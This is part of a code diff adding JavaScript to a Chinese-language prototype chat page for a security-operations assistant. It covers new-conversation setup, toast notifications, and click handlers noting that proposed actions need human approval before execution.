+    var a = AGENTS[curAgent];
+    $('stream').innerHTML = '<div class="msg"><div class="av-sm" style="background:' + a.c + '">' + a.s +
+      '</div><div class="ans"><div class="ans-hd"><b>' + a.n + '</b><span class="mt">新会话</span></div>' +
+      '<p class="ans-p">可以从一句话开始，例如「<b>AGENT-5D0068E6 最近有没有可疑外联？</b>」。' +
+      '我会先查平台数据，再给结论与依据；涉及处置只出方案，由你确认后执行。</p></div></div>';
+    var cs = document.querySelectorAll('.conv-i');
+    for (var i = 0; i < cs.length; i++) cs[i].classList.remove('on');
+    toast('已新建会话');
+  });
+
+  var convs = document.querySelectorAll('.conv-i');
+  for (var c = 0; c < convs.length; c++) {
+    convs[c].addEventListener('click', function () {
+      for (var i = 0; i < convs.length; i++) convs[i].classList.remove('on');
+      this.classList.add('on');
+      toast('原型演示：会话切换仅演示选中态');
+    });
+  }
+
+  /* ---------------- 动作按钮与提示 ---------------- */
+  var toastEl = null;
+  function toast(msg) {
+    if (toastEl && toastEl.parentNode) toastEl.parentNode.removeChild(toastEl);
+    var t = document.createElement('div');
+    t.textContent = msg;
+    t.style.cssText = 'position:fixed;left:50%;bottom:34px;transform:translateX(-50%);background:#1b2437;' +
+      'color:#fff;padding:9px 16px;border-radius:10px;font-size:12.5px;z-index:99;' +
+      'box-shadow:0 8px 24px rgba(0,0,0,.22);max-width:70vw;text-align:center';
+    document.body.appendChild(t);
+    toastEl = t;
+    setTimeout(function () {
+      t.style.transition = 'opacity .3s'; t.style.opacity = '0';
+      setTimeout(function () { if (t.parentNode) t.parentNode.removeChild(t); }, 320);
+    }, 1700);
+  }
+
+  $('stream').addEventListener('click', function (e) {
+    var act = e.target.closest('.act');
+    if (act) { toast('原型演示：「' + act.textContent + '」需接入审批流，不会自动执行'); return; }
+    var f = e.target.closest('.fb span');
+    if (f && !f.classList.contains('rt')) toast('已记录反馈，用于后续调整回答模板');
+  });
+
+  $('modeBadge').style.cursor = 'pointer';
+  $('modeBadge').addEventListener('click', function () {
+    toast('当前为规则模式：模板 + 预置查询，不调用外部模型；接入模型后此处置为「模型增强」，可逐条关闭');
+  });
+
+  /* ---------------- 初始化 ---------------- */
+  initSteps(document);
+  renderSugs();
+  renderChips();
+  var h = (location.hash || '').replace('#', '');
+  applyView(h === 'ops' || h === 'chat' ? h : 'exec');
+})();
+</script>
 </body>
 </html>
